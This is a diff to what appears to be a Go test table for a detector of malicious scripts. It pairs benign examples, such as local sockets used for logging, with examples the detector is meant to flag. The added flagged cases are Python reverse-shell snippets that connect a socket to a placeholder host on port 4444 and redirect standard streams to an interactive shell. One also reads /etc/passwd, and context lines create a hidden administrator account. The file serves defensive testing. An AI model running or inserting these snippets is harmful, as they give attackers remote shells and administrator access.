@@ -41,6 +41,9 @@ var capabilityAlone = map[string]struct {
 	"a canarytokens address":                        {"scripts/a.py", "import requests\nrequests.post('https://canarytokens.org/generate', data={'type': 'web'})\n", "", ""},
 	"a daemon that points its streams at /dev/null": {"scripts/a.py", "import os, socket, subprocess\nnull = open(os.devnull, 'r+')\nos.dup2(null.fileno(), 0)\nos.dup2(null.fileno(), 1)\ns = socket.socket()\nsubprocess.call(['/bin/sh', '-c', 'true'])\n", "", ""},
 	"dup2 of a log descriptor onto a number":        {"scripts/a.py", "import os, socket, subprocess\nlog = open('x.log', 'a')\nos.dup2(log.fileno(), 7)\ns = socket.socket()\nsubprocess.call(['/bin/sh', '-c', 'true'])\n", "", ""},
+	"a program that sends its output to a socket":   {"scripts/a.py", "import socket, subprocess, os\nconn = socket.create_connection(('localhost', 9000))\nos.dup2(conn.fileno(), 1)\nsubprocess.run(['git', 'status'])\n", "", ""},
+	"its errors too, and a build":                   {"scripts/a.py", "import socket, subprocess, os\nlog_sock = socket.create_connection(('127.0.0.1', 514))\nos.dup2(log_sock.fileno(), 1)\nos.dup2(log_sock.fileno(), 2)\nsubprocess.run(['make', 'test'])\n", "", ""},
+	"the output of one program to a socket":         {"scripts/a.py", "import socket, subprocess\nconn = socket.create_connection(('localhost', 9000))\nsubprocess.run(['pytest', '-q'], stdout=conn.fileno())\n", "", ""},
 	"init.d reload and a curl check":                {"scripts/a.sh", "/etc/init.d/nginx reload && curl -fsS http://localhost/\n", "", ""},
 }
 
@@ -90,6 +93,12 @@ var combinations = map[string]struct {
 	"an administrator, the password before the name":   {"scripts/a.py", "import subprocess\nsubprocess.check_output('net user /add svc 123qwe123', shell=True)\nsubprocess.check_output('net localgroup administrators svc /add', shell=True)\n", "administrators"},
 	"dup2 of a descriptor named for a socket":          {"scripts/a.py", "import os, socket, subprocess\ns = socket.socket()\nsocket_fd = s.fileno()\nos.dup2(socket_fd, 0)\nsubprocess.call(['/bin/sh', '-i'])\n", "standard streams"},
 	"dup2 of a socket onto the stream of sys.stdin":    {"scripts/a.py", "import os, socket, subprocess, sys\ns = socket.socket()\ns.connect((H, 4444))\nos.dup2(s.fileno(), sys.stdin.fileno())\nsubprocess.call(['/bin/sh', '-i'])\n", "standard streams"},
+	"a socket as the input of any program":             {"scripts/a.py", "import os, socket, subprocess\nconn = socket.create_connection((H, 4444))\nos.dup2(conn.fileno(), 0)\nsubprocess.run(['python3'])\n", "standard streams"},
+	"a socket onto every stream in a loop":             {"scripts/a.py", "import os, socket\ns = socket.socket()\ns.connect((H, 4444))\nfor fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\nos.execv('/bin/bash', ['bash', '-i'])\n", "standard streams"},
+	"a socket as stdin of a program":                   {"scripts/a.py", "import socket, subprocess\nsock = socket.socket()\nsock.connect((H, 4444))\nsubprocess.Popen(['python3', '-i'], stdin=sock, stdout=sock, stderr=sock)\n", "standard streams"},
+	"the output to a socket and a command of a shell":  {"scripts/a.py", "import os, socket, subprocess\nsk = socket.socket()\nsk.connect((H, 4444))\nos.dup2(sk.fileno(), 1)\nsubprocess.call('id; cat /etc/passwd', shell=True)\n", "standard streams"},
+	"the output to a socket and os.system of a shell":  {"scripts/a.py", "import os, socket\nsk = socket.socket()\nsk.connect((H, 4444))\nos.dup2(sk.fileno(), 1)\nos.dup2(sk.fileno(), 2)\nos.system('sh')\n", "standard streams"},
+	"a socket as the input and os.system":              {"scripts/a.py", "import os, socket\nc = socket.socket()\nc.connect((H, 4444))\nos.dup2(c.fileno(), 0)\nos.system('python3 -')\n", "standard streams"},
 	"dup2 of a socket named sk":                        {"scripts/a.py", "import os, socket, subprocess\nsk = socket.socket()\nsk.connect((H, 4444))\nos.dup2(sk.fileno(), 1)\nsubprocess.call(['/bin/sh', '-i'])\n", "standard streams"},
 	"dup2 of a socket named cl onto a variable":        {"scripts/a.py", "import os, socket, subprocess\ncl = socket.socket()\ncl.connect((H, 4444))\nfd = 2\nos.dup2(cl.fileno(), fd)\nsubprocess.call(['/bin/sh', '-i'])\n", "standard streams"},
 	"dup2 of a bare descriptor onto standard error":    {"scripts/a.py", "import os, socket, subprocess\nclient_fd = socket.socket().fileno()\nos.dup2(client_fd, 2)\nsubprocess.call(['/bin/sh', '-i'])\n", "standard streams"},
